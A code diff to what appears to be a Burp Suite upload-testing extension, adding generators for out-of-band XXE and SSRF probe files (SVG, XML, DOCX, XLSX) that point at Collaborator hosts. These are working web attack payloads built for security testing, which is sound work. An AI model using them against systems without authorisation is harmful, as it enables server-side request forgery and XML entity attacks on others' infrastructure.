@@ -1,5 +1,6 @@
 package io.github.begdebekir.burp.uploadbreaker;
 
+import java.nio.charset.StandardCharsets;
 import java.util.ArrayList;
 import java.util.LinkedHashSet;
 import java.util.List;
@@ -313,5 +314,65 @@ public final class UploadLogic {
         if (contentType == null) return false;
         String c = contentType.toLowerCase(Locale.ROOT);
         return c.contains("text/html") || c.contains("image/svg") || c.contains("xhtml") || c.contains("text/xml") || c.contains("application/xml");
+    }
+
+    // -------------------------------------------------------------- out-of-band parser probes (XXE / SSRF)
+
+    /**
+     * A file that only causes an interaction when the server <b>parses</b> it: external entities (XXE) in SVG, XML and Office
+     * documents, or an external image in an SVG that a renderer / thumbnailer fetches.
+     *
+     * @param xxe true for external-entity probes, false for plain external-resource fetches (SSRF)
+     */
+    public record OobVariant(String label, String filename, String contentType, String content, String host, boolean xxe) {}
+
+    /** One probe per parser family; {@code hosts} supplies a fresh Collaborator host for each. */
+    public static List<OobVariant> oobVariants(java.util.function.Supplier<String> hosts) {
+        List<OobVariant> out = new ArrayList<>();
+        String h = hosts.get();
+        out.add(new OobVariant("SVG with external entity (XXE)", "ub_xxe.svg", "image/svg+xml",
+                "<?xml version=\"1.0\" standalone=\"no\"?>\n<!DOCTYPE svg [<!ENTITY % ub SYSTEM \"http://" + h + "/svg.dtd\"> %ub;]>\n"
+                        + "<svg xmlns=\"http://www.w3.org/2000/svg\" width=\"10\" height=\"10\"><text x=\"0\" y=\"9\">ub</text></svg>", h, true));
+        h = hosts.get();
+        out.add(new OobVariant("SVG with external image (SSRF in image processing)", "ub_ssrf.svg", "image/svg+xml",
+                "<?xml version=\"1.0\" standalone=\"no\"?>\n<svg xmlns=\"http://www.w3.org/2000/svg\" xmlns:xlink=\"http://www.w3.org/1999/xlink\" width=\"10\" height=\"10\">"
+                        + "<image xlink:href=\"http://" + h + "/img.png\" href=\"http://" + h + "/img.png\" width=\"10\" height=\"10\"/></svg>", h, false));
+        h = hosts.get();
+        out.add(new OobVariant("XML with external entity (XXE)", "ub_xxe.xml", "text/xml",
+                "<?xml version=\"1.0\"?>\n<!DOCTYPE r [<!ENTITY % ub SYSTEM \"http://" + h + "/xml.dtd\"> %ub;]>\n<r>ub</r>", h, true));
+        h = hosts.get();
+        out.add(new OobVariant("DOCX with external entity (XXE)", "ub_xxe.docx", "application/vnd.openxmlformats-officedocument.wordprocessingml.document",
+                office(h, "word/document.xml", "<w:document xmlns:w=\"http://schemas.openxmlformats.org/wordprocessingml/2006/main\"><w:body><w:p><w:r><w:t>ub</w:t></w:r></w:p></w:body></w:document>",
+                        "application/vnd.openxmlformats-officedocument.wordprocessingml.document.main+xml"), h, true));
+        h = hosts.get();
+        out.add(new OobVariant("XLSX with external entity (XXE)", "ub_xxe.xlsx", "application/vnd.openxmlformats-officedocument.spreadsheetml.sheet",
+                office(h, "xl/workbook.xml", "<workbook xmlns=\"http://schemas.openxmlformats.org/spreadsheetml/2006/main\"><sheets/></workbook>",
+                        "application/vnd.openxmlformats-officedocument.spreadsheetml.sheet.main+xml"), h, true));
+        return out;
+    }
+
+    /** A minimal Office Open XML package whose main part declares an external parameter entity; returned as ISO-8859-1 text. */
+    static String office(String host, String mainPart, String mainXml, String mainType) {
+        String dtd = "<?xml version=\"1.0\" encoding=\"UTF-8\" standalone=\"yes\"?>\n<!DOCTYPE ub [<!ENTITY % ub SYSTEM \"http://" + host + "/office.dtd\"> %ub;]>\n";
+        java.io.ByteArrayOutputStream bo = new java.io.ByteArrayOutputStream();
+        try (java.util.zip.ZipOutputStream z = new java.util.zip.ZipOutputStream(bo)) {
+            String types = "<?xml version=\"1.0\" encoding=\"UTF-8\" standalone=\"yes\"?>\n<Types xmlns=\"http://schemas.openxmlformats.org/package/2006/content-types\">"
+                    + "<Default Extension=\"rels\" ContentType=\"application/vnd.openxmlformats-package.relationships+xml\"/><Default Extension=\"xml\" ContentType=\"application/xml\"/>"
+                    + "<Override PartName=\"/" + mainPart + "\" ContentType=\"" + mainType + "\"/></Types>";
+            String rels = "<?xml version=\"1.0\" encoding=\"UTF-8\" standalone=\"yes\"?>\n<Relationships xmlns=\"http://schemas.openxmlformats.org/package/2006/relationships\">"
+                    + "<Relationship Id=\"rId1\" Type=\"http://schemas.openxmlformats.org/officeDocument/2006/relationships/officeDocument\" Target=\"" + mainPart + "\"/></Relationships>";
+            entry(z, "[Content_Types].xml", dtd + types.substring(types.indexOf("<Types")));
+            entry(z, "_rels/.rels", rels);
+            entry(z, mainPart, dtd + mainXml);
+        } catch (java.io.IOException e) {
+            throw new IllegalStateException(e);
+        }
+        return new String(bo.toByteArray(), StandardCharsets.ISO_8859_1);
+    }
+
+    private static void entry(java.util.zip.ZipOutputStream z, String name, String text) throws java.io.IOException {
+        z.putNextEntry(new java.util.zip.ZipEntry(name));
+        z.write(text.getBytes(StandardCharsets.UTF_8));
+        z.closeEntry();
     }
 }
